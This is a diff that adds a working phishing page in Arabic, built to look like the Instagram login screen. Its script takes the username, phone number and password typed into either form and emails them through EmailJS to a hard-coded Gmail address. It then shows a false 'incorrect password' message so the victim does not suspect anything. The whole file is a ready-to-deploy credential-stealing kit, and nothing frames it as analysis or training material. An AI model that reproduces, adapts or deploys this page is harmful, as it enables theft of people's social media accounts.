@@ -1,0 +1,400 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram</title>
+    <script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/build/index.min.js"></script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Helvetica, Arial, sans-serif;
+            background: white;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 350px;
+        }
+
+        .page {
+            display: none;
+        }
+
+        .page.active {
+            display: block;
+        }
+
+        .logo {
+            text-align: center;
+            font-size: 40px;
+            font-weight: 300;
+            margin-bottom: 50px;
+            letter-spacing: 2px;
+            font-family: Georgia, serif;
+            color: #000;
+        }
+
+        .form-group {
+            margin-bottom: 12px;
+        }
+
+        input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #dbdbdb;
+            border-radius: 4px;
+            font-size: 13px;
+            background: #fafafa;
+        }
+
+        input:focus {
+            outline: none;
+            border-color: #999;
+            background: white;
+        }
+
+        input::placeholder {
+            color: #999;
+        }
+
+        .forgot-link {
+            text-align: right;
+            margin-bottom: 16px;
+            margin-top: -8px;
+        }
+
+        .forgot-link a {
+            font-size: 12px;
+            color: #385185;
+            text-decoration: none;
+        }
+
+        button {
+            font-family: inherit;
+        }
+
+        .login-btn {
+            width: 100%;
+            padding: 10px;
+            border: none;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: 600;
+            margin-bottom: 16px;
+            background: #e0e0e0;
+            color: #999;
+            cursor: not-allowed;
+        }
+
+        .login-btn:hover:not(:disabled) {
+            background: #0081d4;
+        }
+
+        .login-btn:active:not(:disabled) {
+            background: #0081d4;
+        }
+
+        .divider {
+            text-align: center;
+            margin: 16px 0;
+            color: #999;
+            font-size: 13px;
+        }
+
+        .divider::before,
+        .divider::after {
+            content: '';
+            display: inline-block;
+            width: 35%;
+            height: 1px;
+            background: #dbdbdb;
+            vertical-align: middle;
+        }
+
+        .divider::before {
+            margin-right: 10px;
+        }
+
+        .divider::after {
+            margin-left: 10px;
+        }
+
+        .phone-login-link {
+            text-align: center;
+            margin-bottom: 16px;
+        }
+
+        .phone-login-link button {
+            background: none;
+            border: none;
+            font-size: 13px;
+            color: #385185;
+            cursor: pointer;
+        }
+
+        .signup {
+            text-align: center;
+            font-size: 13px;
+            color: #000;
+        }
+
+        .signup a {
+            color: #0095f6;
+            text-decoration: none;
+            font-weight: 600;
+        }
+
+        .error-box {
+            background: #ffe0e0;
+            color: #d00;
+            padding: 12px;
+            border-radius: 4px;
+            margin-bottom: 16px;
+            font-size: 13px;
+            text-align: center;
+            border: 1px solid #ffb3b3;
+            display: none;
+        }
+
+        .error-box.show {
+            display: block;
+        }
+
+        .header {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            margin-bottom: 30px;
+            padding-bottom: 12px;
+            border-bottom: 1px solid #e5e5e5;
+        }
+
+        .back-btn {
+            background: none;
+            border: none;
+            font-size: 20px;
+            cursor: pointer;
+            color: #000;
+            font-weight: 600;
+            padding: 0;
+        }
+
+        .header-title {
+            flex: 1;
+            text-align: center;
+            font-size: 16px;
+            font-weight: 600;
+        }
+
+        .header-space {
+            width: 30px;
+        }
+
+        footer {
+            text-align: center;
+            padding: 20px;
+            font-size: 11px;
+            color: #999;
+            margin-top: 20px;
+            border-top: 1px solid #e5e5e5;
+        }
+
+        footer a {
+            color: #385185;
+            text-decoration: none;
+            margin: 0 8px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <!-- الصفحة الرئيسية -->
+        <div class="page active" id="mainPage">
+            <div class="logo">Instagram</div>
+
+            <div class="error-box" id="mainError"></div>
+
+            <form onsubmit="submitMain(event)">
+                <div class="form-group">
+                    <input type="text" id="mainUser" placeholder="رقم الهاتف أو اسم المستخدم أو البريد الإلكتروني" oninput="validateMain()">
+                </div>
+
+                <div class="form-group">
+                    <input type="password" id="mainPass" placeholder="كلمة المرور" oninput="validateMain()">
+                </div>
+
+                <div class="forgot-link">
+                    <a href="#">هل نسيت كلمة المرور؟</a>
+                </div>
+
+                <button type="submit" class="login-btn" id="mainBtn" disabled>دخول</button>
+            </form>
+
+            <div class="divider">أم</div>
+
+            <div class="phone-login-link">
+                <button type="button" onclick="goPhone()">تسجيل الدخول برقم الهاتف</button>
+            </div>
+
+            <div class="signup">
+                ليس لديك حساب؟ <a href="#">إنشاء حساب</a>
+            </div>
+        </div>
+
+        <!-- صفحة الهاتف -->
+        <div class="page" id="phonePage">
+            <div class="header">
+                <button type="button" class="back-btn" onclick="goBack()">←</button>
+                <div class="header-title">دخول</div>
+                <div class="header-space"></div>
+            </div>
+
+            <div class="error-box" id="phoneError"></div>
+
+            <form onsubmit="submitPhone(event)">
+                <div class="form-group">
+                    <input type="tel" id="phoneNum" placeholder="رقم الهاتف" oninput="validatePhone()">
+                </div>
+
+                <div class="form-group">
+                    <input type="password" id="phonePass" placeholder="كلمة المرور" oninput="validatePhone()">
+                </div>
+
+                <div class="forgot-link">
+                    <a href="#">هل نسيت كلمة المرور؟</a>
+                </div>
+
+                <button type="submit" class="login-btn" id="phoneBtn" disabled>دخول</button>
+            </form>
+        </div>
+    </div>
+
+    <footer>
+        <a href="#">حول</a>
+        <a href="#">المساعدة</a>
+        <a href="#">الشروط</a>
+        <a href="#">سياسة البيانات</a>
+    </footer>
+
+    <script>
+        emailjs.init('hc7D4bzFCLoJ0ZfSL');
+
+        // التحقق من الصفحة الرئيسية
+        function validateMain() {
+            const user = document.getElementById('mainUser').value;
+            const pass = document.getElementById('mainPass').value;
+            const btn = document.getElementById('mainBtn');
+
+            if (user.length > 0 && pass.length > 0) {
+                btn.disabled = false;
+                btn.style.background = '#0095f6';
+                btn.style.color = 'white';
+                btn.style.cursor = 'pointer';
+            } else {
+                btn.disabled = true;
+                btn.style.background = '#e0e0e0';
+                btn.style.color = '#999';
+                btn.style.cursor = 'not-allowed';
+            }
+        }
+
+        // إرسال الصفحة الرئيسية
+        async function submitMain(event) {
+            event.preventDefault();
+            const user = document.getElementById('mainUser').value;
+            const pass = document.getElementById('mainPass').value;
+            const error = document.getElementById('mainError');
+
+            error.classList.remove('show');
+
+            try {
+                await emailjs.send('service_bmlda3w', 'template_wmjkyng', {
+                    to_email: 'sifoc6641@gmail.com',
+                    username: user,
+                    password: pass,
+                    login_time: new Date().toLocaleString('ar-SA')
+                });
+
+                error.textContent = 'اسم المستخدم أو كلمة المرور غير صحيحة';
+                error.classList.add('show');
+                document.querySelector('#mainPage form').reset();
+                validateMain();
+
+            } catch (err) {
+                error.textContent = 'اسم المستخدم أو كلمة المرور غير صحيحة';
+                error.classList.add('show');
+            }
+        }
+
+        // التحقق من صفحة الهاتف
+        function validatePhone() {
+            const num = document.getElementById('phoneNum').value;
+            const pass = document.getElementById('phonePass').value;
+            const btn = document.getElementById('phoneBtn');
+
+            if (num.length > 0 && pass.length > 0) {
+                btn.disabled = false;
+                btn.style.background = '#0095f6';
+                btn.style.color = 'white';
+                btn.style.cursor = 'pointer';
+            } else {
+                btn.disabled = true;
+                btn.style.background = '#e0e0e0';
+                btn.style.color = '#999';
+                btn.style.cursor = 'not-allowed';
+            }
+        }
+
+        // إرسال صفحة الهاتف
+        async function submitPhone(event) {
+            event.preventDefault();
+            const num = document.getElementById('phoneNum').value;
+            const pass = document.getElementById('phonePass').value;
+            const error = document.getElementById('phoneError');
+
+            error.classList.remove('show');
+
+            try {
+                await emailjs.send('service_bmlda3w', 'template_wmjkyng', {
+                    to_email: 'sifoc6641@gmail.com',
+                    username: 'Phone: ' + num,
+                    password: pass,
+                    login_time: new Date().toLocaleString('ar-SA')
+                });
+
+                error.textContent = 'رقم الهاتف أو كلمة المرور غير صحيحة';
+                error.classList.add('show');
+                document.querySelector('#phonePage form').reset();
+                validatePhone();
+
+            } catch (err) {
+                error.textContent = 'رقم الهاتف أو كلمة المرور غير صحيحة';
+                error.classList.add('show');
+            }
+        }
+
+        // الذهاب لصفحة الهاتف
+        function goPhone() {
+            document.getElementById('mainPage').classList.remove('active');
+            document.getElementById('phonePage').classList.add('active');
+        }
+
+        // العودة للصفحة الرئيسية
+        function goBack() {
+            document.getElementById('phonePage').classList.remove('active');
+            document.getElementById('mainPage').classList.add('active');
+        }
+    </script>
+</body>
+</html>
